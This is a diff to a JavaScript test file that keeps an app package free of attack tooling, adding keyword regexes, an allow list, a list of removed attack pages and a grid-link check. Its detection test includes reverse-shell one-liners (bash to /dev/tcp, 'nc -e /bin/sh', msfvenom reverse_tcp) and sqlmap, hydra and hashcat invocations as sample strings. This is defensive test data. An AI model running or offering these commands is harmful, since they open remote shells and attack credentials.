@@ -31,6 +31,8 @@ const TERMS = [
   /pentest/i,
   /whiterabbit/i,
   /google ?dorks?|\bghdb\b|exploit lab|red team operator/i,
+  /bug[ -]?bount(y|ies)|hackerone|hacktivity|bugcrowd|intigriti|yeswehack/i,
+  /darknode[ -]?os\b/i,
 ];
 
 // Defensive mentions, each explained.
@@ -46,7 +48,15 @@ const ALLOW = [
   { file: "renderer/app.js", phrase: "basic-pentesting-1", why: "that practice VM's URL" },
   { file: "lib/scope/hosts.js", phrase: "sqlmap hydra medusa", why: "the AI host guard names network commands so it can catch the host they target and hold the call" },
   { file: "test/scope/wiring.test.mjs", phrase: null, why: "asserts that attack tool names are absent from the Assistant (lists them as negative checks)" },
+  { file: /^track-b\//, phrase: "Darknode OS", why: "design notes of the separate Darknode OS project; track-b is not packaged (package.json build.files) and the app does not read it" },
+  { file: /^track-b\//, phrase: "darknode-os", why: "file and repo names in those same Darknode OS design notes" },
+  { file: "test/fixtures/darknode-web-paths.json", phrase: null, why: "generated list of every path darknode.ai serves; web-links.test.mjs decides which ones the app may link to, and the grid check below refuses attack pages" },
 ];
+
+// Pages removed from the website as attack tooling or as Darknode OS (webshell is the old id
+// that led to the removed pentestconsole). The Web tools grid may not link to them again.
+const REMOVED_PAGES = ["hydra", "aegis", "vanguard", "wirelesslab", "xsslab", "socialeng", "ghdb", "vmlab",
+  "webshell", "pentestconsole", "darknode-os"];
 
 function trackedFiles() {
   return execFileSync("git", ["ls-files"], { cwd: ROOT }).toString().split("\n")
@@ -99,12 +109,23 @@ group("defensive-only: no attack tooling anywhere in the package", () => {
     assert.ok(app.includes('["training", "Training labs and CTFs"]'), "Training label");
   });
 
+  test("the Web tools grid links none of the removed attack or Darknode OS pages", () => {
+    const app = readFileSync(join(ROOT, "renderer/app.js"), "utf8");
+    const block = app.match(/const GROUPS = \[\n([\s\S]*?)\n\s*\];/);
+    assert.ok(block, "flagship() GROUPS found");
+    const ids = [...block[1].matchAll(/\["([\w-]+)", "/g)].map((m) => m[1]);
+    assert.ok(ids.length > 20, "grid ids read");
+    const bad = ids.filter((id) => REMOVED_PAGES.includes(id) || /darknode[ -]?os/i.test(id));
+    assert.equal(bad.length, 0, "removed pages in the grid: " + bad.join(", "));
+  });
+
   test("the terms catch what they should", () => {
     const hit = (s) => TERMS.some((re) => re.test(s));
     for (const s of ["msfvenom -p linux/x64/shell_reverse_tcp", "hashcat -m 0", "Reverse Shell Generator", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
-      "nc -lvnp 4444 -e /bin/sh", "sqlmap -u x", "hydra -l admin", "use exploit/multi/handler", "revshells.com", "pentest", "FROM jimscard/whiterabbit-neo", "Google Dorks", "Exploit Lab", "Red Team Operator"])
+      "nc -lvnp 4444 -e /bin/sh", "sqlmap -u x", "hydra -l admin", "use exploit/multi/handler", "revshells.com", "pentest", "FROM jimscard/whiterabbit-neo", "Google Dorks", "Exploit Lab", "Red Team Operator",
+      "HackerOne", "https://www.bugcrowd.com/", "Intigriti", "YesWeHack", "HackerOne Hacktivity", "bug bounty platforms", "Bug-bounty", "Build Darknode OS", "darknode-os-distro", "DarknodeOS"])
       assert.ok(hit(s), s);
-    for (const s of ["nmap -sT -sV", "CISA Known Exploited Vulnerabilities", "security headers", "subfinder -d", "port scanner", "brute-force protection"])
+    for (const s of ["nmap -sT -sV", "CISA Known Exploited Vulnerabilities", "security headers", "subfinder -d", "port scanner", "brute-force protection", "Darknode OSINT", "Blue Team Labs Online", "MITRE D3FEND"])
       assert.notOk(hit(s), s);
   });
 });
